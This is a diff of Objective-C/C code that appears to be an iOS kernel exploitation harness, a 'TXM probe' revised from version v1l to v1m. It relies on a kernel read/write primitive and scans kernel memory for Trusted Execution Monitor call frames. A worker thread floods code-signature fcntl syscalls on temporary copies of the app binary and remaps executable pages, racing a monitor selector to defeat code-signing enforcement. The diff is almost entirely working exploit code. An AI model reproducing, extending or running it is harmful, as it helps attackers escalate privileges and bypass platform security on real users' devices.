@@ -139,12 +139,10 @@ void DemoRunSbxKrw(void (^completion)(BOOL passed)) {
 #import <stdatomic.h>
 #import <stdlib.h>
 #import <string.h>
+#import <dlfcn.h>
 
 extern int csops(pid_t pid, unsigned int ops, void* useraddr, size_t usersize);
 extern int syscall(int number, ...);
-extern kern_return_t mach_vm_remap(vm_map_t target_task, uint64_t *target_address, uint64_t size,
-                                  uint64_t mask, int flags, vm_map_t src_task, uint64_t src_address,
-                                  boolean_t copy, vm_prot_t *cur_prot, vm_prot_t *max_prot, vm_inherit_t inheritance);
 extern void sys_icache_invalidate(void *addr, size_t size);
 
 #define TXMP1_LOG(fmt, ...) do { \
@@ -153,12 +151,12 @@ extern void sys_icache_invalidate(void *addr, size_t size);
     fprintf(stdout, "[TXMP1] %s\n", [_l UTF8String]); fflush(stdout); \
 } while (0)
 
-#define P1L_NMODES 6
+#define P1M_NMODES 6
 
 static uint64_t gKmapMin = 0;
 static uint64_t gKmapMax = 0;
-static uint64_t P1lRd64(const uint8_t* p) { uint64_t v = 0; memcpy(&v, p, 8); return v; }
-static uint32_t P1lRd32(const uint8_t* p) { uint32_t v = 0; memcpy(&v, p, 4); return v; }
+static uint64_t P1mRd64(const uint8_t* p) { uint64_t v = 0; memcpy(&v, p, 8); return v; }
+static uint32_t P1mRd32(const uint8_t* p) { uint32_t v = 0; memcpy(&v, p, 4); return v; }
 static BOOL TXMP1Read(uint64_t addr, void* out, size_t size) {
     if (size == 0) return YES;
     if (addr < 0xffff800000000000ULL) return NO;
@@ -170,10 +168,10 @@ static volatile int gEStage = 0;
 static volatile int gEStop = 0;
 static volatile uint64_t gEPort = 0;
 static volatile uint64_t gECycles = 0;
-static volatile int gP1lMode = 0;
-static volatile uint64_t gP1lOps[P1L_NMODES];
-static volatile uint64_t gP1lOK[P1L_NMODES];
-static volatile uint32_t gP1lErr[P1L_NMODES];
+static volatile int gP1mMode = 0;
+static volatile uint64_t gP1mOps[P1M_NMODES];
+static volatile uint64_t gP1mOK[P1M_NMODES];
+static volatile uint32_t gP1mErr[P1M_NMODES];
 
 typedef struct {
     int64_t fs_file_start;
@@ -182,248 +180,241 @@ typedef struct {
     uint64_t fs_fsignatures_size;
     char fs_cdhash[20];
     int fs_hash_type;
-} P1lFSigs;
+} P1mFSigs;
+
+typedef kern_return_t (*P1mRemapFn)(vm_map_t, uint64_t*, uint64_t, uint64_t, int, vm_map_t, uint64_t, boolean_t, vm_prot_t*, vm_prot_t*, vm_inherit_t);
+typedef kern_return_t (*P1mProtFn)(vm_map_t, uint64_t, uint64_t, boolean_t, vm_prot_t);
+typedef kern_return_t (*P1mDeallocFn)(vm_map_t, uint64_t, uint64_t);
 
 static uint8_t* gSigBuf = NULL;
-static uint64_t gSigSize = 0;
-static uint64_t gSigFileOff = 0;
+static uint64_t gSigSize = 0, gSigFileOff = 0;
+static uint8_t* gDylibSigBuf = NULL;
+static uint64_t gDylibSigSize = 0;
+static uint8_t* gMainBinBuf = NULL;
+static uint64_t gMainFsize = 0;
 static int gMainFd = -1;
-static char gMachoPaths[12][1024];
-static int gNMacho = 0;
-static uint64_t gArenaBase = 0;
+static char gExePathC[1024] = {0};
+static char gTmpDirC[1024] = {0};
 
-static BOOL P1lGetCodeSig(const char* path, uint64_t* dataoff, uint64_t* datasize) {
-    int fd = open(path, O_RDONLY);
-    if (fd < 0) return NO;
-    uint8_t hdr[4096];
-    ssize_t n = read(fd, hdr, sizeof(hdr));
-    if (n < 64) { close(fd); return NO; }
-    uint32_t magic = P1lRd32(hdr);
-    if (magic != 0xfeedfacf) { close(fd); return NO; }
-    uint32_t ncmds = P1lRd32(hdr + 16);
-    uint32_t sizeofcmds = P1lRd32(hdr + 20);
-    if (sizeofcmds < 32 || sizeofcmds > sizeof(hdr) - 32 || (uint32_t)n < 32 + sizeofcmds) {
-        if (lseek(fd, 0, SEEK_SET) < 0) { close(fd); return NO; }
-        uint8_t* full = (uint8_t*)malloc(sizeofcmds + 32);
-        ssize_t r2 = read(fd, full, sizeofcmds + 32);
-        if (r2 < (ssize_t)(32 + sizeofcmds)) { free(full); close(fd); return NO; }
-        memcpy(hdr, full, 0); // keep hdr small unused
-        uint32_t off = 32;
-        BOOL found = NO;
-        for (uint32_t i = 0; i < ncmds && off + 16 <= 32 + sizeofcmds; i++) {
-            uint32_t cmd = P1lRd32(full + off);
-            uint32_t csz = P1lRd32(full + off + 4);
-            if (csz < 8) break;
-            if (cmd == 0x1d && csz >= 16) {
-                *dataoff = P1lRd32(full + off + 8);
-                *datasize = P1lRd32(full + off + 12);
-                found = YES; break;
-            }
-            off += csz;
+static uint32_t P1mCdExecFlags(const uint8_t* blob, uint64_t bsz) {
+    if (bsz < 12) return 0xffffffffu;
+    uint32_t cnt = __builtin_bswap32(*(const uint32_t*)(blob + 8));
+    for (uint32_t i = 0; i < cnt && i < 16; i++) {
+        const uint8_t* ent = blob + 12 + i * 8;
+        if ((const uint8_t*)(ent + 8) > blob + bsz) break;
+        uint32_t st = __builtin_bswap32(*(const uint32_t*)ent);
+        uint32_t so = __builtin_bswap32(*(const uint32_t*)(ent + 4));
+        if (so + 0x54 > bsz) continue;
+        if (st == 0 || (st >= 0x1000 && st <= 0x1004)) {
+            const uint8_t* cd = blob + so;
+            uint32_t ver = __builtin_bswap32(*(const uint32_t*)(cd + 8));
+            if (ver >= 0x20400) return __builtin_bswap32(*(const uint32_t*)(cd + 0x50));
         }
-        free(full); close(fd);
-        return found && *datasize > 0x100 && *datasize < 0x500000;
     }
-    uint32_t off = 32;
-    BOOL found = NO;
-    for (uint32_t i = 0; i < ncmds && off + 16 <= 32 + sizeofcmds; i++) {
-        uint32_t cmd = P1lRd32(hdr + off);
-        uint32_t csz = P1lRd32(hdr + off + 4);
-        if (csz < 8) break;
-        if (cmd == 0x1d && csz >= 16) {
-            *dataoff = P1lRd32(hdr + off + 8);
-            *datasize = P1lRd32(hdr + off + 12);
-            found = YES; break;
-        }
-        off += csz;
-    }
-    close(fd);
-    return found && *datasize > 0x100 && *datasize < 0x500000;
+    return 0xffffffffu;
 }
 
-static int P1lMakeTmpFd(const char* tmpDir, int tag) {
+static BOOL P1mExtractSig(const char* path, uint8_t** outB, uint64_t* outS, uint64_t* outOff, uint32_t* outExecFlags, uint32_t* outFiletype) {
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return NO;
+    uint8_t hdr[16384];
+    ssize_t n = read(fd, hdr, sizeof(hdr));
+    if (n < 64) { close(fd); return NO; }
+    if (P1mRd32(hdr) != 0xfeedfacf) { close(fd); return NO; }
+    uint32_t ncmds = P1mRd32(hdr + 16), sizeofcmds = P1mRd32(hdr + 20);
+    if (outFiletype) *outFiletype = P1mRd32(hdr + 12);
+    if (32 + sizeofcmds > sizeof(hdr) || ncmds > 1024) { close(fd); return NO; }
+    uint32_t off = 32, doff = 0, dsz = 0;
+    for (uint32_t i = 0; i < ncmds && off + 16 <= 32 + sizeofcmds; i++) {
+        uint32_t cmd = P1mRd32(hdr + off), csz = P1mRd32(hdr + off + 4);
+        if (csz < 8) break;
+        if (cmd == 0x1d && csz >= 16) { doff = P1mRd32(hdr + off + 8); dsz = P1mRd32(hdr + off + 12); break; }
+        off += csz;
+    }
+    if (!doff || dsz < 0x100 || dsz > 0x500000) { close(fd); return NO; }
+    uint8_t* b = (uint8_t*)malloc(dsz);
+    if (!b) { close(fd); return NO; }
+    if (pread(fd, b, dsz, (off_t)doff) != (ssize_t)dsz) { free(b); close(fd); return NO; }
+    close(fd);
+    *outB = b; *outS = dsz; if (outOff) *outOff = doff;
+    if (outExecFlags) *outExecFlags = P1mCdExecFlags(b, dsz);
+    return YES;
+}
+
+static int P1mMakeMachoTmpFd(int* genCounter) {
     char p[1200];
-    snprintf(p, sizeof(p), "%sp1l_%u_%d.bin", tmpDir, (unsigned int)getpid(), tag);
+    int gen = (*genCounter)++;
+    snprintf(p, sizeof(p), "%sp1m_cp_%u_%d.macho", gTmpDirC, (unsigned int)getpid(), gen);
     int fd = open(p, O_RDWR | O_CREAT | O_TRUNC, 0644);
-    if (fd >= 0) unlink(p);
+    if (fd < 0) return -1;
+    unlink(p);
+    if (!gMainBinBuf || gMainFsize == 0 || write(fd, gMainBinBuf, (size_t)gMainFsize) != (ssize_t)gMainFsize) {
+        close(fd); return -1;
+    }
     return fd;
 }
 
-static void* P1lWorker(void* arg) {
+static void* P1mWorker(void* arg) {
     (void)arg;
     gEPort = (uint64_t)pthread_mach_thread_np(pthread_self());
-    char tmpDir[1024] = {0};
-    char mainExe[1024] = {0};
     @autoreleasepool {
         NSString* td = NSTemporaryDirectory();
-        if (td) strlcpy(tmpDir, [td UTF8String], sizeof(tmpDir));
+        if (td) strlcpy(gTmpDirC, [td UTF8String], sizeof(gTmpDirC));
         NSString* ep = [[NSBundle mainBundle] executablePath];
-        if (ep) strlcpy(mainExe, [ep UTF8String], sizeof(mainExe));
+        if (ep) strlcpy(gExePathC, [ep UTF8String], sizeof(gExePathC));
         NSString* bp = [[NSBundle mainBundle] bundlePath];
+        uint32_t mainFt = 0, mainExFl = 0;
+        if (ep) {
+            P1mExtractSig([ep UTF8String], &gSigBuf, &gSigSize, &gSigFileOff, &mainExFl, &mainFt);
+            int fd = open([ep UTF8String], O_RDONLY);
+            if (fd >= 0) {
+                struct stat st;
+                if (fstat(fd, &st) == 0 && st.st_size > 0x1000) {
+                    gMainFsize = (uint64_t)st.st_size;
+                    gMainBinBuf = (uint8_t*)malloc(gMainFsize);
+                    size_t done = 0;
+                    while (gMainBinBuf && done < gMainFsize) {
+                        ssize_t r = read(fd, gMainBinBuf + done, gMainFsize - done);
+                        if (r <= 0) break;
+                        done += (size_t)r;
+                    }
+                }
+                close(fd);
+            }
+        }
+        uint32_t dyExFl = 0xffffffffu, dyFt = 0; NSString* dyPath = nil;
         if (bp) {
             NSFileManager* fm = [NSFileManager defaultManager];
             NSDirectoryEnumerator* en = [fm enumeratorAtPath:bp];
             NSString* rel;
-            while ((rel = [en nextObject]) != nil && gNMacho < 12) {
-                if (![rel.pathExtension isEqualToString:@""] && ![rel.pathExtension isEqualToString:@"dylib"]) {
-                    // Only inspect extensionless binaries or .dylib; skip resources quickly by extension
-                    if (![rel.pathExtension isEqualToString:@"dylib"]) continue;
-                }
+            while ((rel = [en nextObject]) != nil) {
+                if (ep && [[bp stringByAppendingPathComponent:rel] isEqualToString:ep]) continue;
                 NSString* full = [bp stringByAppendingPathComponent:rel];
-                uint64_t doff = 0, dsz = 0;
-                if (P1lGetCodeSig([full UTF8String], &doff, &dsz)) {
-                    strlcpy(gMachoPaths[gNMacho], [full UTF8String], 1024);
-                    gNMacho++;
-                }
-            }
-        }
-    }
-    if (mainExe[0]) {
-        uint64_t doff = 0, dsz = 0;
-        if (P1lGetCodeSig(mainExe, &doff, &dsz)) {
-            int fd = open(mainExe, O_RDONLY);
-            if (fd >= 0) {
-                uint8_t* b = (uint8_t*)malloc(dsz);
-                if (b && pread(fd, b, dsz, (off_t)doff) == (ssize_t)dsz) {
-                    gSigBuf = b; gSigSize = dsz; gSigFileOff = doff;
+                uint8_t* b = NULL; uint64_t s = 0, o = 0; uint32_t exf = 0xffffffffu, ft = 0;
+                if (P1mExtractSig([full UTF8String], &b, &s, &o, &exf, &ft) && ft != 2) {
+                    if (!gDylibSigBuf) { gDylibSigBuf = b; gDylibSigSize = s; dyExFl = exf; dyFt = ft; dyPath = full; }
+                    else free(b);
                 } else if (b) free(b);
-                close(fd);
             }
         }
-        if (gNMacho < 12) { strlcpy(gMachoPaths[gNMacho], mainExe, 1024); gNMacho++; }
-        gMainFd = open(mainExe, O_RDONLY);
+        TXMP1_LOG(@"P1m sig info: mainFt=%u mainExecFlags=%#x mainSig=%llu dyFt=%u dyExecFlags=%#x dySig=%llu dyPath=%@ mainFsize=%llu",
+                  mainFt, mainExFl, (unsigned long long)gSigSize, dyFt, dyExFl, (unsigned long long)gDylibSigSize, dyPath ?: @"NONE", (unsigned long long)gMainFsize);
     }
-    // Pre-map executable pages of our own main binary for mach_vm_remap carrier
-    void* execSrc = NULL;
-    if (gMainFd >= 0) execSrc = mmap(NULL, 0x10000, PROT_READ | PROT_EXEC, MAP_PRIVATE, gMainFd, 0);
+    gMainFd = open(gExePathC, O_RDONLY);
+    void* execSrc = gMainFd >= 0 ? mmap(NULL, 0x10000, PROT_READ | PROT_EXEC, MAP_PRIVATE, gMainFd, 0) : MAP_FAILED;
     if (execSrc == MAP_FAILED) execSrc = NULL;
-    // Reserve 64MB arena for MAP_FIXED / mach_vm_remap carriers
-    void* ar = mmap(NULL, 0x4000000, PROT_NONE, MAP_PRIVATE | MAP_ANON, -1, 0);
-    if (ar != MAP_FAILED) gArenaBase = (uint64_t)ar;
 
-    TXMP1_LOG(@"P1l worker ready sigSize=%llu sigOff=%llu nMacho=%d mainFd=%d execSrc=%p arena=%#llx",
-              (unsigned long long)gSigSize, (unsigned long long)gSigFileOff, gNMacho, gMainFd, execSrc,
-              (unsigned long long)gArenaBase);
+    P1mRemapFn fnRemap = (P1mRemapFn)dlsym(RTLD_DEFAULT, "mach_vm_remap");
+    P1mProtFn fnProt = (P1mProtFn)dlsym(RTLD_DEFAULT, "mach_vm_protect");
+    P1mDeallocFn fnDealloc = (P1mDeallocFn)dlsym(RTLD_DEFAULT, "mach_vm_deallocate");
+    uint32_t selfTaskPort = (uint32_t)mach_task_self();
 
-    int curTmpFd = P1lMakeTmpFd(tmpDir, 0);
-    int tmpGen = 0;
-    uint64_t keyCounter = 0x200000;
+    uint64_t ringDst[2048]; memset(ringDst, 0, sizeof(ringDst));
+    int ringN = 0, ringIdx = 0;
+    int realGen = 0;
+    int curTmpFd = P1mMakeMachoTmpFd(&realGen);
+
+    TXMP1_LOG(@"P1m worker ready execSrc=%p mainFd=%d tmpFd=%d fnRemap=%p fnProt=%p fnDealloc=%p",
+              execSrc, gMainFd, curTmpFd, (void*)fnRemap, (void*)fnProt, (void*)fnDealloc);
+
     gEStage = 1;
     int lastMode = -1;
     uint64_t localOps = 0, localOK = 0;
     uint32_t lastErr = 0;
-    uint64_t rot = 0;
+    uint64_t rot = 0, keyOff = 0;
 
     while (!gEStop) {
-        int m = gP1lMode;
-        if (m < 0 || m >= P1L_NMODES) m = 0;
+        int m = gP1mMode;
+        if (m < 0 || m >= P1M_NMODES) m = 0;
         if (m != lastMode) {
             if (lastMode >= 0) {
-                gP1lOps[lastMode] = localOps; gP1lOK[lastMode] = localOK; gP1lErr[lastMode] = lastErr;
+                gP1mOps[lastMode] = localOps; gP1mOK[lastMode] = localOK; gP1mErr[lastMode] = lastErr;
             }
             localOps = 0; localOK = 0; lastErr = 0; lastMode = m;
         }
-        P1lFSigs fs;
-        memset(&fs, 0, sizeof(fs));
-        long ret = 0;
-        int err = 0;
-        switch (m) {
-            case 0: {
-                // F_ADDSIGS on fresh unlinked tmp vnode with unique fs_file_start
-                if ((rot % 512) == 511 || curTmpFd < 0) {
-                    if (curTmpFd >= 0) close(curTmpFd);
-                    curTmpFd = P1lMakeTmpFd(tmpDir, ++tmpGen);
-                }
-                fs.fs_file_start = (int64_t)keyCounter++;
-                fs.fs_blob_start = (uint64_t)gSigBuf;
-                fs.fs_blob_size = gSigSize;
+        long ret = -1; uint32_t err = 0;
+        if (m <= 2) {
+            if ((rot % 64) == 63 || curTmpFd < 0) {
+                if (curTmpFd >= 0) close(curTmpFd);
+                curTmpFd = P1mMakeMachoTmpFd(&realGen);
+            }
+            uint64_t maxPages = gMainFsize > 0x4000 ? ((gMainFsize - 0x2000) >> 14) : 1;
+            uint64_t pageOff = ((keyOff++) % (maxPages ? maxPages : 1)) * 0x4000ULL;
+            P1mFSigs fs; memset(&fs, 0, sizeof(fs));
+            fs.fs_file_start = (int64_t)pageOff;
+            if (m == 0) {
+                uint8_t* b = gDylibSigBuf ? gDylibSigBuf : gSigBuf;
+                uint64_t bs = gDylibSigBuf ? gDylibSigSize : gSigSize;
+                fs.fs_blob_start = (uint64_t)b; fs.fs_blob_size = bs;
+                if (b && curTmpFd >= 0) ret = syscall(406, curTmpFd, 59, &fs); else { ret = -1; err = 22; }
+                if (ret < 0 && !err) err = errno;
+            } else if (m == 1) {
+                fs.fs_blob_start = (uint64_t)gSigBuf; fs.fs_blob_size = gSigSize;
                 if (gSigBuf && curTmpFd >= 0) ret = syscall(406, curTmpFd, 59, &fs); else { ret = -1; err = 22; }
                 if (ret < 0 && !err) err = errno;
-                break;
-            }
-            case 1: {
-                // F_ADDSIGS on main binary vnode with unique fs_file_start
-                fs.fs_file_start = (int64_t)keyCounter++;
-                fs.fs_blob_start = (uint64_t)gSigBuf;
-                fs.fs_blob_size = gSigSize;
-                if (gSigBuf && gMainFd >= 0) ret = syscall(406, gMainFd, 59, &fs); else { ret = -1; err = 22; }
+            } else {
+                fs.fs_blob_start = gSigFileOff - (uint64_t)pageOff; fs.fs_blob_size = gSigSize;
+                if (gSigBuf && curTmpFd >= 0) ret = syscall(406, curTmpFd, 61, &fs); else { ret = -1; err = 22; }
                 if (ret < 0 && !err) err = errno;
-                break;
             }
-            case 2: {
-                // F_ADDFILESIGS on main binary vnode, unique fs_file_start, wrapped fs_blob_start to point at gSigFileOff
-                uint64_t k = keyCounter++;
-                fs.fs_file_start = (int64_t)k;
-                fs.fs_blob_start = gSigFileOff - k;
-                fs.fs_blob_size = gSigSize;
-                if (gSigBuf && gMainFd >= 0) ret = syscall(406, gMainFd, 61, &fs); else { ret = -1; err = 22; }
-                if (ret < 0 && !err) err = errno;
-                break;
+        } else if (m == 3) {
+            if (fnRemap && fnProt && fnDealloc && execSrc) {
+                uint64_t dst = 0; vm_prot_t cp = 0, mp = 0;
+                uint64_t src = (uint64_t)execSrc + ((rot & 3) * 0x4000ULL);
+                kern_return_t kr = fnRemap(selfTaskPort, &dst, 0x4000, 0, 1, selfTaskPort, src, (boolean_t)(rot & 1), &cp, &mp, 2);
+                if (kr == KERN_SUCCESS) {
+                    vm_prot_t prot = (rot & 2) ? 5 : 7;
+                    kern_return_t kr2 = fnProt(selfTaskPort, dst, 0x4000, 0, prot);
+                    volatile uint8_t t = *(volatile uint8_t*)dst; (void)t;
+                    fnDealloc(selfTaskPort, dst, 0x4000);
+                    ret = 0; err = (uint32_t)kr2;
+                } else { ret = -1; err = (uint32_t)kr; }
             }
-            case 3: {
-                // F_ADDFILESIGS_FOR_DYLD_SIM on main binary embedded sig (cache-hit revalidation path)
-                fs.fs_file_start = 0;
-                fs.fs_blob_start = gSigFileOff;
-                fs.fs_blob_size = gSigSize;
-                fs.fs_fsignatures_size = sizeof(fs);
-                if (gSigBuf && gMainFd >= 0) ret = syscall(406, gMainFd, 83, &fs); else { ret = -1; err = 22; }
-                if (ret < 0 && !err) err = errno;
-                break;
+        } else if (m == 4) {
+            if (fnRemap && fnProt && fnDealloc && execSrc) {
+                uint64_t dst = 0; vm_prot_t cp = 0, mp = 0;
+                kern_return_t kr = fnRemap(selfTaskPort, &dst, 0x4000, 0, 1, selfTaskPort, (uint64_t)execSrc, 1, &cp, &mp, 2);
+                if (kr == KERN_SUCCESS) {
+                    fnProt(selfTaskPort, dst, 0x4000, 0, (rot & 2) ? 5 : 7);
+                    volatile uint8_t t = *(volatile uint8_t*)dst; (void)t;
+                    if (ringN == 2048 && ringDst[ringIdx]) fnDealloc(selfTaskPort, ringDst[ringIdx], 0x4000);
+                    ringDst[ringIdx] = dst;
+                    ringIdx = (ringIdx + 1) % 2048;
+                    if (ringN < 2048) ringN++;
+                    ret = 0; err = 0;
+                } else { ret = -1; err = (uint32_t)kr; }
             }
-            case 4: {
-                // Signed PROT_EXEC mmap at varying addresses + page touch
-                if (gNMacho > 0 && gArenaBase) {
-                    const char* mp = gMachoPaths[rot % gNMacho];
-                    int mfd = (rot % gNMacho == 0 && gMainFd >= 0) ? dup(gMainFd) : open(mp, O_RDONLY);
-                    if (mfd >= 0) {
-                        size_t mlen = 0x10000;
-                        uint64_t slot = (rot % 512);
-                        void* hint = (void*)(gArenaBase + slot * 0x20000);
-                        void* p = mmap(hint, mlen, PROT_READ | PROT_EXEC, MAP_PRIVATE | MAP_FIXED, mfd, 0);
-                        if (p != MAP_FAILED) {
-                            volatile uint64_t sum = 0;
-                            for (int pg = 0; pg < (int)(mlen / 0x4000); pg++) sum += *(volatile uint8_t*)((uint8_t*)p + pg * 0x4000);
-                            (void)sum;
-                            munmap(p, mlen);
-                            ret = 0;
-                        } else { ret = -1; err = errno; }
-                        close(mfd);
-                    } else { ret = -1; err = errno; }
-                }
-                break;
-            }
-            case 5: {
-                // mach_vm_remap of signed executable pages to fresh addresses
-                if (execSrc && gArenaBase) {
-                    uint64_t dst = gArenaBase + ((rot % 256) * 0x40000) + 0x800000;
-                    uint64_t src = (uint64_t)execSrc;
-                    vm_prot_t cp = 0, mp = 0;
-                    kern_return_t kr = mach_vm_remap(mach_task_self(), &dst, 0x10000, 0, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,
-                                                     mach_task_self(), src, 1, &cp, &mp, VM_INHERIT_NONE);
-                    if (kr == KERN_SUCCESS) {
-                        volatile uint64_t sum = 0;
-                        for (int pg = 0; pg < 4; pg++) sum += *(volatile uint8_t*)((uint8_t*)dst + pg * 0x4000);
-                        (void)sum;
-                        munmap((void*)dst, 0x10000);
-                        ret = 0;
-                    } else { ret = -1; err = (uint32_t)kr; }
-                } else { ret = -1; err = 22; }
-                break;
+        } else {
+            if (gMainFd >= 0 && gMainFsize > 0x10000) {
+                uint64_t maxOff = (gMainFsize - 0x8000) & ~0x3fffULL;
+                if (maxOff < 0x4000) maxOff = 0x4000;
+                uint64_t off = ((rot & 0x3fULL) * 0x4000ULL) % maxOff;
+                void* p = mmap(NULL, 0x8000, PROT_READ | PROT_EXEC, MAP_PRIVATE, gMainFd, (off_t)off);
+                if (p != MAP_FAILED) {
+                    volatile uint8_t a = *(volatile uint8_t*)p;
+                    volatile uint8_t b = *(volatile uint8_t*)((uint8_t*)p + 0x4000);
+                    (void)a; (void)b;
+                    munmap(p, 0x8000);
+                    ret = 0; err = 0;
+                } else { ret = -1; err = errno; }
             }
         }
         localOps++;
-        if (ret == 0) localOK++; else if (!err) err = errno;
-        lastErr = (uint32_t)err;
+        if (ret == 0) localOK++;
+        lastErr = err;
         rot++;
         if ((localOps & 0xf) == 0) {
-            gP1lOps[m] = localOps; gP1lOK[m] = localOK; gP1lErr[m] = lastErr;
+            gP1mOps[m] = localOps; gP1mOK[m] = localOK; gP1mErr[m] = lastErr;
             gECycles++;
         }
     }
+    if (fnDealloc) {
+        for (int i = 0; i < 2048; i++) if (ringDst[i]) fnDealloc(selfTaskPort, ringDst[i], 0x4000);
+    }
     if (curTmpFd >= 0) close(curTmpFd);
-    gP1lOps[lastMode >= 0 ? lastMode : 0] = localOps;
-    gP1lOK[lastMode >= 0 ? lastMode : 0] = localOK;
-    gP1lErr[lastMode >= 0 ? lastMode : 0] = lastErr;
+    gP1mOps[lastMode >= 0 ? lastMode : 0] = localOps;
+    gP1mOK[lastMode >= 0 ? lastMode : 0] = localOK;
+    gP1mErr[lastMode >= 0 ? lastMode : 0] = lastErr;
     return NULL;
 }
 
@@ -431,15 +422,15 @@ typedef struct {
     uint64_t pPtr, csPtr, o;
     uint32_t pOff, csOff, sel, origQ0Hi, na, nout;
     int isCatA;
-} P1lCand;
+} P1mCand;
 
-static sigjmp_buf gP1lJmp;
-static void P1lSigHandler(int sig) { siglongjmp(gP1lJmp, sig); }
+static sigjmp_buf gP1mJmp;
+static void P1mSigHandler(int sig) { siglongjmp(gP1mJmp, sig); }
 
-static void P1lPostDeinitExecTest(void) {
-    struct sigaction sa; memset(&sa, 0, sizeof(sa)); sa.sa_handler = P1lSigHandler;
+static void P1mPostDeinitExecTest(void) {
+    struct sigaction sa; memset(&sa, 0, sizeof(sa)); sa.sa_handler = P1mSigHandler;
     sigaction(SIGSEGV, &sa, NULL); sigaction(SIGBUS, &sa, NULL); sigaction(SIGILL, &sa, NULL);
-    int jv = sigsetjmp(gP1lJmp, 1);
+    int jv = sigsetjmp(gP1mJmp, 1);
     if (jv != 0) { TXMP1_LOG(@"POSTEXEC signal caught sig=%d", jv); return; }
     void* p = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
     if (p == MAP_FAILED) { TXMP1_LOG(@"POSTEXEC anon RW mmap failed errno=%d", errno); return; }
@@ -467,7 +458,7 @@ static void P1lPostDeinitExecTest(void) {
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      TXMP1_LOG(@"TXMP1 PROBE START v1l (fcntl codesig carriers + signed mmap/remap scan + tightly-gated wrapper-frame sel41 race)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1m (fcntl codesig carriers + signed mmap/remap scan + tightly-gated wrapper-frame sel41 race)");
       int st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
       if (st != KRWStatusOK) {
           TXMP1_LOG(@"krw_init failed cleanly: %@", krw_last_error());
@@ -503,10 +494,10 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       TXMP1Read(txmAS + 0x30, &allow0, 1);
       TXMP1_LOG(@"txmAS=%#llx type24=%u allow0=%u csflags=%#x pmap=%#llx map=%#llx", (unsigned long long)txmAS, asType24, allow0, csflags0, (unsigned long long)pmap, (unsigned long long)map);
 
-      gEStage = 0; gEStop = 0; gEPort = 0; gECycles = 0; gP1lMode = 0;
-      for (int i = 0; i < P1L_NMODES; i++) { gP1lOps[i] = 0; gP1lOK[i] = 0; gP1lErr[i] = 0; }
+      gEStage = 0; gEStop = 0; gEPort = 0; gECycles = 0; gP1mMode = 0;
+      for (int i = 0; i < P1M_NMODES; i++) { gP1mOps[i] = 0; gP1mOK[i] = 0; gP1mErr[i] = 0; }
       pthread_t wth;
-      pthread_create(&wth, NULL, P1lWorker, NULL);
+      pthread_create(&wth, NULL, P1mWorker, NULL);
       for (int i = 0; i < 4000 && gEStage != 1; i++) usleep(1000);
       for (int i = 0; i < 2000 && gEPort == 0; i++) usleep(1000);
       __sync_synchronize();
@@ -526,15 +517,15 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
 
       uint8_t* buf = (uint8_t*)malloc(0x4000);
       uint8_t allowAfter = allow0;
-      double modeTargetRate[P1L_NMODES]; for (int i = 0; i < P1L_NMODES; i++) modeTargetRate[i] = 0;
+      double modeTargetRate[P1M_NMODES]; for (int i = 0; i < P1M_NMODES; i++) modeTargetRate[i] = 0;
       const uint64_t modQ0 = 0x0100000000000029ULL; // sel=41, failure_fatal=0, failure_silent=1
 
       if (ksBase && asType24 != 1) {
           // Phase 1: empirical scan of 6 carrier modes (2.0s each = ~12s)
-          for (int m = 0; m < P1L_NMODES; m++) {
-              gP1lMode = m; __sync_synchronize();
+          for (int m = 0; m < P1M_NMODES; m++) {
+              gP1mMode = m; __sync_synchronize();
               usleep(20000);
-              uint64_t ops0 = gP1lOps[m], ok0 = gP1lOK[m];
+              uint64_t ops0 = gP1mOps[m], ok0 = gP1mOK[m];
               uint32_t sh[64] = {0}, n0h[64] = {0};
               uint64_t strict = 0, catA = 0, catB = 0, n0tot = 0;
               int snaps = 0;
@@ -547,21 +538,21 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
                   snaps++;
                   if (krw_kreadbuf(ksBase, buf, 0x4000) != KRWStatusOK) continue;
                   for (uint32_t o = 0x40; o <= 0x3e00; o += 8) {
-                      uint64_t csPtr = P1lRd64(buf + o + 8);
+                      uint64_t csPtr = P1mRd64(buf + o + 8);
                       if (csPtr != ksBase + o + 0xd8) continue;
-                      uint64_t pPtr = P1lRd64(buf + o);
+                      uint64_t pPtr = P1mRd64(buf + o);
                       if ((pPtr & 7) || pPtr < csPtr || (pPtr - csPtr) > 0x50 || ((pPtr - csPtr) & 0xf)) continue;
                       uint32_t pOff = (uint32_t)(pPtr - ksBase);
                       uint32_t csOff = (uint32_t)(csPtr - ksBase);
                       if (pOff + 0x20 > 0x4000 || csOff + 8 > 0x4000 || pOff < 0x100) continue;
-                      uint32_t sel = P1lRd32(buf + pOff);
-                      uint32_t na = P1lRd32(buf + pOff + 0xc);
-                      uint32_t nout = P1lRd32(buf + pOff + 0x10);
+                      uint32_t sel = P1mRd32(buf + pOff);
+                      uint32_t na = P1mRd32(buf + pOff + 0xc);
+                      uint32_t nout = P1mRd32(buf + pOff + 0x10);
                       if (sel < 1 || sel > 56 || na > 7 || nout > 8) continue;
-                      uint64_t regs0 = P1lRd64(buf + o + 0x18);
+                      uint64_t regs0 = P1mRd64(buf + o + 0x18);
                       if (regs0 < 0x1000000ULL || regs0 >= 0xffffff0000000000ULL) continue;
                       strict++; sh[sel]++;
-                      uint64_t c0 = P1lRd64(buf + csOff);
+                      uint64_t c0 = P1mRd64(buf + csOff);
                       if (nout == 0 && na >= 1 && na <= 5 && sel != 41) {
                           if (c0 == txmAS) { catA++; }
                           else { n0tot++; n0h[sel]++; if (sel == 21 || sel == 24) catB++; }
@@ -569,8 +560,8 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
                   }
               }
               double secs = 2.0;
-              double opsRate = (double)(gP1lOps[m] - ops0) / secs;
-              uint64_t okOps = gP1lOK[m] - ok0;
+              double opsRate = (double)(gP1mOps[m] - ops0) / secs;
+              uint64_t okOps = gP1mOK[m] - ok0;
               modeTargetRate[m] = (double)(catA + catB) / secs;
               NSString* hs = @"", *nh = @"";
               for (int s = 1; s <= 56; s++) {
